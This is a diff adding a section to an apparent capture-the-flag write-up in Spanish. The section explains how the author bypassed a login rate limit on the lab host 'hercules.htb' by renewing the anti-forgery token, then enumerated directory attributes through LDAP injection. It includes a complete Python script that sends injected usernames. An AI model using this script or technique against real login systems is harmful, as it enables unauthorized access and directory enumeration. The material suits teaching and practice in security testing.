@@ -515,3 +515,74 @@ Por su parte, la introducción del paréntesis de apertura ocasionaba un comport
 <img src="assets/10.png">
 
 La correlación de estas observaciones permitió formular una hipótesis de especial relevancia: la posible existencia de una vulnerabilidad de inyección LDAP en el mecanismo de autenticación. Esta hipótesis encontraba sustento en la significación sintáctica de los caracteres identificados dentro de las expresiones de filtrado LDAP, particularmente el asterisco, utilizado como carácter comodín en determinadas condiciones de búsqueda, y el paréntesis de apertura, empleado en la delimitación estructural de los filtros. La generación de respuestas divergentes ante su introducción resultaba compatible con una eventual incorporación insuficientemente neutralizada de datos controlados por el usuario a expresiones de consulta LDAP.
+
+<p align="center"><strong><u>Ratelimit Bypass & LDAP Injection</u></strong></p>
+
+La identificación de indicios compatibles con una vulnerabilidad de inyección LDAP motivó la profundización en los mecanismos de autenticación y en las restricciones operativas impuestas por la aplicación. La eventual explotación de este vector requería efectuar múltiples consultas sucesivas para inferir progresivamente la información almacenada en el servicio de directorio, circunstancia que situaba las limitaciones de frecuencia previamente observadas entre los principales condicionantes técnicos de la investigación. En consecuencia, se procedió a examinar los elementos responsables de preservar la integridad de las solicitudes de autenticación y su posible relación con los mecanismos de control de sesiones.
+
+Durante el análisis de las peticiones HTTP interceptadas se identificó el parámetro __RequestVerificationToken, incorporado al formulario de autenticación. Su presencia resultaba coherente con la utilización de mecanismos antifalsificación destinados a mitigar ataques de tipo Cross-Site Request Forgery (CSRF), mediante la validación de información asociada al contexto de la solicitud. La manipulación deliberada de dicho parámetro provocó una respuesta HTTP 500 Internal Server Error, comportamiento que evidenciaba una alteración del procesamiento ordinario de la petición, aunque no permitía establecer de manera concluyente si el rechazo procedía exclusivamente de la validación antifalsificación o de una excepción interna desencadenada durante su tratamiento.
+
+<img src="assets/11.png">
+
+El análisis del mecanismo permitió distinguir entre la información de sesión transmitida mediante la cabecera HTTP Cookie y el valor antifalsificación incorporado al cuerpo de la solicitud. En implementaciones basadas en ASP.NET, estos elementos pueden intervenir conjuntamente en la verificación de la legitimidad de las peticiones, de modo que la modificación aislada del token no constituye necesariamente una vía válida para superar los controles establecidos. 
+
+Las comprobaciones posteriores permitieron observar que el establecimiento de una nueva sesión y el acceso al formulario de autenticación proporcionaban información renovada de sesión y validación. Esta circunstancia resultó relevante para comprender las dependencias existentes entre los valores suministrados por el servidor y los parámetros que debían acompañar a las solicitudes posteriores. La conservación de dicha correspondencia constituía un requisito para reproducir adecuadamente el comportamiento de un cliente legítimo durante las pruebas de autenticación.
+
+A partir de estas observaciones, se desarrolló un procedimiento de análisis automatizado mediante Python, orientado a gestionar el contexto de sesión, interpretar las respuestas del servidor y facilitar la evaluación diferencial de los parámetros susceptibles de inyección LDAP. La herramienta incorporaba una interfaz interactiva desde la que podían examinarse distintos atributos del directorio y analizarse las variaciones producidas durante las consultas. Esta instrumentación permitió sistematizar las comprobaciones y reducir la intervención manual necesaria para interpretar los resultados obtenidos.
+
+```python
+from urllib.parse import quote
+import requests, urllib3
+from bs4 import BeautifulSoup
+import traceback
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+class LdapAttribute():
+    def __init__(self):
+        self.session = None
+
+    def get_token_and_cookie(self):
+        try:
+            #<input name="__RequestVerificationToken" type="hidden" value="zyD3lBY3vKF_aBeqcF5G6sC-hl_uBxumwcI6bbs34sI96pac23_ry1jWRcTpiEPj9jZXb7BO0asugh4OEfTUarjkAa7_HJa4pw_BGdVJEEY1" />    
+            self.session = requests.Session()
+            response = self.session.get(url='https://hercules.htb/login', verify=False, timeout=5)
+
+            soup = BeautifulSoup(response.text, 'html.parser')
+            tag = soup.find("input", {"name": "__RequestVerificationToken"})
+
+            if tag and tag.has_attr("value"):
+                return tag.get("value"), self.session.cookies.get("__RequestVerificationToken")
+        except requests.exceptions.RequestException as e:
+            print(f"Error en las peticiones web {e}")
+        except Exception as e:
+            traceback.print_exc()
+        return None
+
+    def request_ldap_attribute(self):
+        print("[+] Obteniendo atributos LDAP:")
+        with open("ldap_attribute.txt", "r") as fields:
+            for field in fields.read().splitlines():
+                payload = quote(f"*)({field}=*")
+                data = self.get_token_and_cookie()
+                if data is not None:
+                    data_post = {
+                        "__RequestVerificationToken": data[0],
+                        "Username": payload,
+                        "Password": "test"
+                    }
+                    cookie = {"__RequestVerificationToken":data[1]}
+                    r = self.session.post(url="https://hercules.htb/Login", cookies=cookie, data=data_post, verify=False)
+                    if("Login attempt failed" in r.text):
+                        print(field)
+
+if __name__ == '__main__':
+    try:
+        ldap = LdapAttribute()
+        ldap.request_ldap_attribute()
+    except requests.exceptions.RequestException as e:
+        print(f"Error en las peticiones web")
+    except KeyboardInterrupt as e:
+        print("[+] Saliendo...")
+    except Exception as e:
+        traceback.print_exc()
+```
